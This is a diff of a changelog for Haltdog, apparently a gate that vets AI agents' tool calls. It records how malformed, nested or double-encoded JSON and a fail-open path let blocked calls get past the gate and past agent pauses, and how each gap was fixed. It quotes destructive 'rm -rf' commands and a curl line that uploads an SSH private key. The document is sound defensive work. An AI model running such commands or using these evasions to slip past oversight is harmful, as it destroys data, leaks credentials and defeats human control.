@@ -151,6 +151,15 @@
 - **Arguments that are not one JSON value** (`{"command": "ls"}{"command": "rm -rf ~/"}`, two calls sent under one
   stream index, or a call with junk after it such as a chat-template token) were read as plain text, where the
   target looked like `~/"}` and passed. Lenient clients run them value by value, so they are read that way now.
+- **JSON inside a string** (`{"request": "{\"cmd\": \"rm -rf /\"}"}`, or arguments encoded twice) is read as JSON.
+- **JSON nested deeper than Python's parser goes** (a few thousand brackets) made the check fail, and the fallback
+  check misses key leaks: a call with such a field beside `curl -d @~/.ssh/id_rsa ...` passed, and JavaScript
+  agents (Claude Code, Gemini CLI) parse it and drop the unknown field. Such arguments, answers, stream events,
+  Ollama lines and Claude Code hook events are now read by their strings and checked. A request nested that deep
+  skipped the whole gate, so a stopped agent whose history held one such call kept going; it meets the gate now.
+- **A pause holds when the gate fails.** When the pre-check failed (a database error, say), Haltdog failed open and
+  forwarded the call even for a stopped task, agent, project or the all-agents pause. Pauses are checked again
+  before failing open.
 - A command under an argument name no list knows (`{"shell_cmd": "rm -rf ~"}`, `{"params": {"cmd": "rm -rf /"}}`)
   was read from the JSON text, where the target looked like `~"}` and passed. Every string in the arguments is read
   on its own line now. Codex CLI's `write_stdin` (`chars`) is read as a command.
